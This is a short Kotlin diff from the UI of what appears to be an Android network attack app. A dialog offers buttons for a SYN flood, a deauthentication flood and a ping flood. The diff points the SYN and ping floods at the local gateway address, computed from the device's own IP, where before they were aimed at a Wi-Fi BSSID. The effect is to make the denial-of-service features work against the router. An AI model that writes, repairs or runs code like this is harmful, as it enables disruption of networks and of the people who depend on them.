@@ -56,12 +56,12 @@ fun NetDialog(n: Net, root: RootShell, attacks: NetAttacks, onClose: () -> Unit)
                 }
             }
             Spacer(Modifier.height(6.dp))
-            TButton("DDOS_SYN_FLOOD") { fire("syn flood") { attacks.synFlood(n.bssid, 80) { log = log + it } } }
+            TButton("DDOS_SYN_FLOOD") { fire("syn flood") { attacks.synFlood(attacks.currentIp().substringBeforeLast(".") + ".1", 80) { log = log + it } } }
             Spacer(Modifier.height(6.dp))
             TButton("DEAUTH_FLOOD") { fire("deauth") { attacks.deauth(n.bssid, "wlan0") { log = log + it } } }
             Spacer(Modifier.height(6.dp))
             TButton("PING_FLOOD") {
-                fire("ping flood") { attacks.pingFlood(n.bssid) { log = log + it } }
+                fire("ping flood") { attacks.pingFlood(attacks.currentIp().substringBeforeLast(".") + ".1") { log = log + it } }
             }
             Spacer(Modifier.height(6.dp))
             TButton("STOP") { job?.cancel(); log = log + "> stopped" }
